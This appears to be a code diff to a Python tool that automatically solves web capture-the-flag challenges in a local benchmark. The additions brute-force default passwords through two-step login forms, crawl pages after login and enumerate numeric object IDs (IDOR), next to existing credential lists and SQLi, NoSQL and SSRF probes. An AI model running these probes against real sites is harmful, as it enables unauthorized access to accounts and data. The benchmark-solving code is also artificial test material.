@@ -40,7 +40,7 @@ CREDS = [("admin", "admin"), ("admin", "password"), ("admin", "admin123"), ("roo
          ("administrator", "administrator"), ("demo", "demo"), ("admin", "")]
 # authed-landing / flag-bearing paths to browse once a session is obtained
 LANDING_PATHS = ["/", "/dashboard", "/admin", "/home", "/account", "/profile", "/me", "/api/me",
-                 "/user", "/users", "/flag", "/flags", "/secret", "/api/flag", "/api/admin"]
+                 "/user", "/users", "/orders", "/flag", "/flags", "/secret", "/api/flag", "/api/admin"]
 
 GQL_PATHS = ["/graphql", "/api/graphql", "/query", "/v1/graphql"]
 SSRF_PARAMS = ["url", "uri", "target", "dest", "fetch", "callback", "next", "image", "proxy", "u", "link"]
@@ -62,12 +62,14 @@ JWT_COOKIE_NAMES = ["session", "token", "access_token"]
 JWT_SEED_PATHS = ["/", "/login", "/me", "/api/me"]
 
 SETCOOKIE_RE = re.compile(r"set-cookie:\s*([^;\r\n]+)", re.I)
+LOCATION_RE = re.compile(r"^location:\s*(\S+)", re.I | re.M)
 TOKEN_FIELD_RE = re.compile(r'"(?:access_token|token|jwt|id_token|auth|session)"\s*:\s*"([^"]+)"', re.I)
 
 
 def run(cmd, cwd=None, timeout=180):
     try:
-        p = subprocess.run(cmd, cwd=cwd, capture_output=True, text=True, timeout=timeout)
+        p = subprocess.run(cmd, cwd=cwd, capture_output=True, text=True,
+                           errors="replace", timeout=timeout)
         return p.returncode, p.stdout or "", p.stderr or ""
     except subprocess.TimeoutExpired:
         return 124, "", "timeout"
@@ -132,6 +134,26 @@ def set_cookie(resp):
     """First Set-Cookie value (name=token) from a `curl -i` response, or None (pure)."""
     m = SETCOOKIE_RE.search(resp or "")
     return m.group(1).strip() if m else None
+
+
+def location(resp):
+    """The Location header value from a `curl -i` response, or None (pure)."""
+    m = LOCATION_RE.search(resp or "")
+    return m.group(1).strip() if m else None
+
+
+def _abs(base, loc):
+    """Resolve a (possibly relative) Location against base → an absolute URL (pure)."""
+    if re.match(r"^https?://", loc or "", re.I):
+        return loc
+    if (loc or "").startswith("/"):
+        return base + loc
+    return base + "/" + (loc or "").lstrip("/")
+
+
+def _passwords_for(u):
+    """Bounded default-password candidates to pair with a username (pure)."""
+    return list(dict.fromkeys(["test", "admin", "password", u, "123456", "letmein", "changeme", ""]))
 
 
 def b64u_decode(s):
@@ -302,16 +324,36 @@ def _post(fetch, url, body, ctype, incl=False, cookie=None, token=None, follow=F
 
 
 def _browse_authed(fetch, base, flag, cookie, token, idpaths, note):
-    """With a freshly-obtained session, browse landing + discovered id-paths for the flag (bounded)."""
-    for p in LANDING_PATHS + [p for p in idpaths if "{" not in p]:
-        c = _cap(_get(fetch, base + p, cookie=cookie, token=token), flag, f"authed:{note}:{p}")
-        if c[0]:
-            return c
-    for p in [p for p in idpaths if "{" in p]:
+    """With a freshly-obtained session, hunt the flag across authed pages: browse landing + known
+    id-paths, follow ONE hop into index-like pages (orders/users/…), then IDOR-enumerate every numeric
+    template found — including links only visible once logged in (e.g. /order/<id>/receipt), which a
+    pre-login path discovery never sees. Bounded."""
+    g = lambda p: _get(fetch, base + p, cookie=cookie, token=token)
+    frontier = list(dict.fromkeys(LANDING_PATHS + [p for p in idpaths if "{" not in p]))
+    seen = set(frontier)
+    links = set()
+    for _hop in range(2):
+        nxt = []
+        for p in frontier[:40]:
+            body = g(p)
+            c = _cap(body, flag, f"authed:{note}:{p}")
+            if c[0]:
+                return c
+            for l in parse_links(body or ""):
+                links.add(l)
+                if l not in seen and re.search(
+                        r"/(orders?|receipts?|items?|users?|accounts?|invoices?|transactions?|history|records?|profiles?|documents?)\b",
+                        l, re.I):
+                    seen.add(l)
+                    nxt.append(l)
+        frontier = nxt
+        if not frontier:
+            break
+    templates = set(p for p in idpaths if "{" in p) | set(numeric_templates(links | seen))
+    for p in sorted(templates):
         tmpl = re.sub(r"\{[^}]+\}", "{}", p)
-        for i in range(0, 16):
-            c = _cap(_get(fetch, base + tmpl.format(i), cookie=cookie, token=token),
-                     flag, f"authed-idor:{note}:{p}={i}")
+        for i in range(0, 26):
+            c = _cap(g(tmpl.format(i)), flag, f"authed-idor:{note}:{p}={i}")
             if c[0]:
                 return c
     return None, None
@@ -357,6 +399,35 @@ def _probe_default_creds(fetch, base, flag, idpaths):
                     c = _browse_authed(fetch, base, flag, ck, tok, idpaths, f"creds:{lp}:{u}")
                     if c[0]:
                         return c
+    return None, None
+
+
+def _probe_twostep_login(fetch, base, flag, idpaths, hints=()):
+    """Two-step username→password login, then authed IDOR browse. Covers the common Flask pattern
+    'POST username to /, redirect to /password/<user>, POST password there' — a single-POST creds
+    sweep sends username+password together and never traverses it. GATED on actually observing the
+    username→password redirect, so it adds ~one request to apps that don't have it."""
+    users = list(dict.fromkeys([u for u, _ in CREDS] + [h for h in hints if h and h.isalnum()]))
+    for fp in ("/", "/login", "/user/login", "/signin", "/account/login"):
+        loc = location(_post(fetch, base + fp, "username=test", FORM_CT, incl=True))
+        if not (loc and re.search(r"pass|pwd|verify|credential|step|otp|2fa", loc, re.I)):
+            continue
+        for u in users:
+            r1 = _post(fetch, base + fp, "username=" + u, FORM_CT, incl=True)
+            loc1, ck1 = location(r1), set_cookie(r1)
+            ppages = list(dict.fromkeys(([_abs(base, loc1)] if loc1 else []) + [base + "/password/" + u]))
+            for pp in ppages:
+                for pw in _passwords_for(u):
+                    r2 = _post(fetch, pp, "password=" + pw, FORM_CT, incl=True, cookie=ck1)
+                    c = _cap(r2, flag, f"2step-login:{u}/{pw or '-'}")
+                    if c[0]:
+                        return c
+                    ck = set_cookie(r2) or ck1
+                    if ck:
+                        c = _browse_authed(fetch, base, flag, ck, None, idpaths, f"2step:{u}")
+                        if c[0]:
+                            return c
+        return None, None  # the pattern matched on this first-path; don't retry the others
     return None, None
 
 
@@ -580,6 +651,7 @@ def probe(base, flag, fetch=curl, hints=()):
 
     for sub in (
         lambda: _probe_default_creds(fetch, base, flag, idpaths),          # 1 default credentials
+        lambda: _probe_twostep_login(fetch, base, flag, idpaths, hints),   #   2-step form login → IDOR
         lambda: _probe_idor(fetch, base, flag, idpaths, cookie),           # 7 wider IDOR + cookie-forge
         lambda: _probe_sqli(fetch, base, flag, idpaths),                   #   SQLi auth-bypass
         lambda: _probe_nosql(fetch, base, flag, idpaths),                  # 3 NoSQL auth-bypass
@@ -705,7 +777,14 @@ def main(argv=None):
     results = []
     with open(out_path, "w") as f:
         for cid in ids:
-            r = solve_one(args.bench_dir, cid)
+            try:
+                r = solve_one(args.bench_dir, cid)
+            except Exception as e:  # one challenge must never kill the whole sweep
+                try:
+                    compose(os.path.join(args.bench_dir, cid), "down", "-v", timeout=60)
+                except Exception:
+                    pass
+                r = {"id": cid, "status": "error", "err": repr(e)[:160]}
             results.append(r)
             f.write(json.dumps(r) + "\n"); f.flush()
             print(f"[{r['status']:12}] {cid}" + (f"  via {r.get('method')}" if r.get("method") else ""), flush=True)
@@ -714,9 +793,10 @@ def main(argv=None):
     nc = [r for r in results if r["status"] == "no-capture"]
     bf = [r for r in results if r["status"] == "build-failed"]
     uf = [r for r in results if r["status"] == "up-failed"]
+    er = [r for r in results if r["status"] == "error"]
     ran = len(cap) + len(nc)
     print("\n==== XBEN AUTO-SOLVE TALLY ====", flush=True)
-    print(f"attempted={len(results)}  built+ran={ran}  build-failed={len(bf)}  up-failed={len(uf)}", flush=True)
+    print(f"attempted={len(results)}  built+ran={ran}  build-failed={len(bf)}  up-failed={len(uf)}  error={len(er)}", flush=True)
     print(f"CAPTURED={len(cap)}/{ran} of cleanly-running (benign auto-probe, fresh per-build flags)", flush=True)
     if cap:
         print("captured:", ", ".join(r["id"] for r in cap), flush=True)
